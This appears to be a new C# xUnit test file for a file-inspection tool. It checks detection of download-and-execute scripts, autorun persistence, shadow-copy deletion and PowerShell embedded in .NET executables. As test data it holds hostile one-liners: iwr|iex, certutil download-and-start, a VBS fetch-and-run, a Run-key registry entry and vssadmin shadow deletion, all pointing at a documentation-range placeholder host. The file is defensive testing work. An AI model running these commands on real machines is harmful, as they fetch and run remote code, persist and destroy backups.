@@ -1,0 +1,270 @@
+using System.Text;
+using Xunit;
+
+namespace FileInspectorX.Tests;
+
+// Inert samples: nothing here runs, and URLs use the 203.0.113.0/24 documentation range.
+public class ScriptDetectionTests
+{
+    [Theory]
+    [InlineData("update.ps1", "iwr http://203.0.113.7/p -UseBasicParsing | iex\r\n")]
+    [InlineData("update.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe %TEMP%\\a.exe\r\nstart \"\" %TEMP%\\a.exe\r\n")]
+    [InlineData("update2.ps1", "Invoke-WebRequest http://203.0.113.7/p/a.exe -OutFile $env:TEMP\\a.exe\r\n(New-Object -ComObject 'WScript.Shell').Run(\"$env:TEMP\\a.exe\")\r\n")]
+    [InlineData("update3.bat", "@echo off\r\ncertutil -urlcache -split -f http://203.0.113.7/a.exe delete.exe\r\nstart \"\" delete.exe\r\n")]
+    [InlineData("update.vbs", "Set x = CreateObject(\"MSXML2.XMLHTTP\")\r\nx.Open \"GET\", \"http://203.0.113.7/a.exe\", False\r\nx.Send\r\nSet st = CreateObject(\"ADODB.Stream\")\r\nst.SaveToFile \"C:\\Users\\Public\\a.exe\", 2\r\nCreateObject(\"WScript.Shell\").Run \"C:\\Users\\Public\\a.exe\"\r\n")]
+    public void Inspect_ScriptThatDownloadsAndRuns_IsNotAllowed(string name, string content)
+    {
+        var assessment = InspectText(name, content).Assessment!;
+
+        Assert.Contains("Script.DownloadExecute", assessment.Codes);
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_ScriptParsingDownloadedTextWithRegex_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("check-version.js", "var x = new ActiveXObject(\"MSXML2.XMLHTTP\");\r\nx.open(\"GET\", \"http://203.0.113.7/p/version.txt\", false);\r\nx.send();\r\nvar m = /version=(\\d+)/.exec(x.responseText);\r\nWScript.Echo(m ? m[1] : \"unknown\");\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Theory]
+    [InlineData("Windows Registry Editor Version 5.00\r\n\r\n[-HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n")]
+    [InlineData("Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"Agent\"=-\r\n")]
+    public void Inspect_RegistryFileRemovingAutorun_IsNotPersistence(string content)
+    {
+        var analysis = InspectText("cleanup.reg", content);
+
+        Assert.DoesNotContain("Script.Persistence", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_RegistryFileAddingAutorun_IsPersistence()
+    {
+        var analysis = InspectText("agent.reg", "Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"Agent\"=\"C:\\\\Users\\\\Public\\\\agent.exe\"\r\n");
+
+        Assert.Contains("Script.Persistence", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_CertutilCacheCleanup_IsNotDownload()
+    {
+        var analysis = InspectText("cleanup.ps1", "certutil -urlcache * delete\r\nStart-Process -FilePath gpupdate.exe -ArgumentList '/force' -Wait\r\n");
+
+        Assert.DoesNotContain("Script.CertutilDownload", analysis.Assessment!.Codes);
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_MarkdownDescribingDownloadAndRun_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("README.markdown", "# Setup\r\n\r\n```\r\ncertutil -urlcache -split -f http://203.0.113.7/agent.msi agent.msi\r\nstart \"\" agent.msi\r\n```\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ShellObjectUsedOnlyForEnvironment_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("check-version.js", "var sh = new ActiveXObject(\"WScript.Shell\");\r\nvar temp = sh.ExpandEnvironmentStrings(\"%TEMP%\");\r\nvar x = new ActiveXObject(\"MSXML2.XMLHTTP\");\r\nx.open(\"GET\", \"http://203.0.113.7/p/version.txt\", false);\r\nx.send();\r\nvar m = /version=(\\d+)/.exec(x.responseText);\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Theory]
+    [InlineData("loadstring(payload)()")]
+    [InlineData("_G.loadstring(payload)()")]
+    public void Inspect_LuaLoadstring_IsLuaExec(string call)
+    {
+        var analysis = InspectText("plugin.lua", "local payload = io.read(\"*a\")\n" + call + "\n");
+
+        Assert.Contains("Script.LuaExec", analysis.Assessment!.Codes);
+    }
+
+    [Theory]
+    [InlineData("eval(payload)")]
+    [InlineData("eval payload")]
+    public void Inspect_RubyEval_IsRubyEval(string call)
+    {
+        var analysis = InspectText("tool.rb", "payload = STDIN.read\n" + call + "\n");
+
+        Assert.Contains("Script.RbEval", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_PowerShellDownloadString_IsNotLabelledLua()
+    {
+        var analysis = InspectText("get.ps1", "$t = (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')\r\n");
+
+        Assert.Contains("Script.WebDownload", analysis.Assessment!.Codes);
+        Assert.DoesNotContain("Script.LuaExec", analysis.Assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_DocumentationDescribingDownloadAndRun_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("Module.xml", "<?xml version=\"1.0\"?>\r\n<doc><member name=\"M:Scan\"><summary>Flags scripts that call Invoke-WebRequest and pipe the result to Invoke-Expression, or use Start-Process.</summary></member></doc>\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ReadmeDescribingDownloadAndRun_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("README.txt", "Setup\r\n\r\nDownload the agent with:\r\n  certutil -urlcache -split -f http://203.0.113.7/agent.msi agent.msi\r\nThen start it with: start \"\" agent.msi\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    // A quarantine copy carries a storage name; the uploaded name decides whether the type is disguised.
+    [Fact]
+    public void Inspect_QuarantinedScriptWithDeclaredScriptName_IsNotDisguised()
+    {
+        var analysis = InspectBytes("0f3c9a.quarantine", Encoding.UTF8.GetBytes("param([string]$Path)\r\nGet-ChildItem -Path $Path -Recurse | Where-Object { $_.Length -gt 1MB } | Select-Object FullName, Length\r\n"), "Get-LargeFiles.ps1");
+
+        Assert.Equal("Get-LargeFiles.ps1", analysis.SourceName);
+        Assert.DoesNotContain("Type.DangerousMismatch", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_BatchFileThatLaunchesPowerShell_StaysBatchAndAllowed()
+    {
+        var analysis = InspectText("Pester.bat", "@echo off\r\nSET DIR=%~dp0%\r\nif '%1'=='/?' goto usage\r\n@PowerShell -NonInteractive -NoProfile -Command \"& Import-Module '%DIR%Pester.psm1'; & { Invoke-Pester -EnableExit }\"\r\ngoto :eof\r\n:usage\r\necho Usage\r\n");
+
+        Assert.Equal("bat", analysis.DetectedExtension);
+        Assert.DoesNotContain("Type.DangerousMismatch", analysis.Assessment!.Codes);
+        Assert.Equal(AssessmentDecision.Allow, analysis.Assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_PowerShellTypesXmlWithScriptBlocks_StaysXml()
+    {
+        var analysis = InspectText("types.ps1xml", "<?xml version=\"1.0\" encoding=\"utf-8\"?>\r\n<Types><Type><Name>System.IO.FileInfo</Name><Members><ScriptProperty><Name>Mode</Name><GetScriptBlock>Get-Item $this | Select-Object -ExpandProperty Mode | Write-Output</GetScriptBlock></ScriptProperty></Members></Type></Types>\r\n");
+
+        Assert.Equal("xml", analysis.DetectedExtension);
+        Assert.Equal(AssessmentDecision.Allow, analysis.Assessment!.Decision);
+    }
+
+    [Fact]
+    public void Inspect_ShadowCopyDeletionAlone_Warns()
+    {
+        var assessment = InspectText("cleanup.cmd", "@echo off\r\nvssadmin delete shadows /all /quiet\r\n").Assessment!;
+
+        Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_DotNetProgramHostingPowerShell_IsJudgedByEmbeddedScript()
+    {
+        var script = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')";
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+
+        var analysis = InspectBytes("UpdateHelper.exe", CreateDotNetPe("System.Management.Automation", encoded));
+
+        Assert.Contains("DotNet.PowerShellHost", analysis.Assessment!.Codes);
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment.Codes);
+        Assert.Equal(AssessmentDecision.Block, analysis.Assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_DotNetProgramHostingAccentedPowerShell_IsJudgedByEmbeddedScript()
+    {
+        var script = "# Résumé àéèêëîïôöùûüç àéèêëîïôöùûüç àéèêëîïôöùûüç àéèêëîïôöùûüç àéèêëîïôöùûüç\r\nIEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')";
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+
+        var analysis = InspectBytes("Résumé helper.exe", CreateDotNetPe("System.Management.Automation", encoded));
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Theory]
+    [InlineData("iwr http://a|iex")]
+    [InlineData("iwr http://ab|iex")]
+    [InlineData("iwr http://abc|iex")]
+    public void Inspect_DotNetProgramHostingShortEncodedScript_IsJudgedByIt(string script)
+    {
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+
+        var analysis = InspectBytes("UpdateHelper.exe", CreateDotNetPe("System.Management.Automation", encoded));
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_LargeDotNetProgramHostingPowerShell_IsJudgedByEmbeddedScript()
+    {
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')"));
+        var bytes = new List<byte>(CreateDotNetPe("Contoso.Core", "Write-Host ready"));
+        bytes.AddRange(new byte[9 * 1024 * 1024]);
+        bytes.AddRange(Encoding.ASCII.GetBytes("\0System.Management.Automation\0"));
+        bytes.AddRange(Encoding.Unicode.GetBytes("\0" + encoded + "\0"));
+
+        var analysis = InspectBytes("UpdateHelper.exe", bytes.ToArray());
+
+        Assert.Contains("DotNet.PowerShellHost", analysis.Assessment!.Codes);
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_DotNetProgramHostingPowerShellWithHugeString_StopsAtTextLimit()
+    {
+        var analysis = InspectBytes("UpdateHelper.exe", CreateDotNetPe("System.Management.Automation", new string('x', 2 * 1024 * 1024)));
+
+        Assert.False(analysis.AnalysisComplete);
+        Assert.Contains("pe:powershell-host-scan-limited", analysis.AnalysisIssues ?? Array.Empty<string>());
+    }
+
+    // A real #US entry: compressed byte length (0x81 0x01 for 257 bytes), UTF-16 text, then a terminal byte.
+    [Fact]
+    public void Inspect_DotNetProgramHostingPowerShell_ReadsUserStringWithLengthPrefix()
+    {
+        var script = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')";
+        script += new string(' ', 96 - script.Length);
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+        Assert.Equal(128, encoded.Length);
+
+        var pe = new List<byte>(CreateDotNetPe("System.Management.Automation", "Write-Host ready"));
+        pe.AddRange(new byte[] { 0x81, 0x01 });
+        pe.AddRange(Encoding.Unicode.GetBytes(encoded));
+        pe.Add(0x00);
+
+        var analysis = InspectBytes("UpdateHelper.exe", pe.ToArray());
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    private static FileAnalysis InspectText(string name, string content) => InspectBytes(name, Encoding.UTF8.GetBytes(content));
+
+    private static FileAnalysis InspectBytes(string name, byte[] content, string? declaredFileName = null)
+    {
+        var directory = Directory.CreateDirectory(Path.Combine(Path.GetTempPath(), "FileInspectorX-" + Guid.NewGuid().ToString("N")));
+        try
+        {
+            var path = Path.Combine(directory.FullName, name);
+            File.WriteAllBytes(path, content);
+            return FileInspector.Inspect(path, new FileInspector.DetectionOptions
+            {
+                DeclaredFileName = declaredFileName,
+                Settings = InspectionSettings.CaptureDefaults() with { AssessmentWarnThreshold = 40, AssessmentBlockThreshold = 70 }
+            });
+        }
+        finally
+        {
+            try { directory.Delete(true); } catch { }
+        }
+    }
+
+    // A minimal PE32 marked as managed (CLR data directory set), followed by an ASCII assembly reference
+    // and a UTF-16 user string, the way a compiled PowerShell wrapper stores them.
+    private static byte[] CreateDotNetPe(string assemblyReference, string userString)
+    {
+        var pe = TestHelpers.CreateMinimalPe();
+        BitConverter.GetBytes(16u).CopyTo(pe, 0x98 + 0x5C);      // NumberOfRvaAndSizes
+        BitConverter.GetBytes(0x2000u).CopyTo(pe, 0x98 + 0x60 + 14 * 8);     // CLR header RVA
+        BitConverter.GetBytes(0x48u).CopyTo(pe, 0x98 + 0x60 + 14 * 8 + 4);   // CLR header size
+        var bytes = new List<byte>(pe);
+        bytes.AddRange(Encoding.ASCII.GetBytes("\0" + assemblyReference + "\0"));
+        bytes.AddRange(Encoding.Unicode.GetBytes("\0" + userString + "\0"));
+        return bytes.ToArray();
+    }
+}
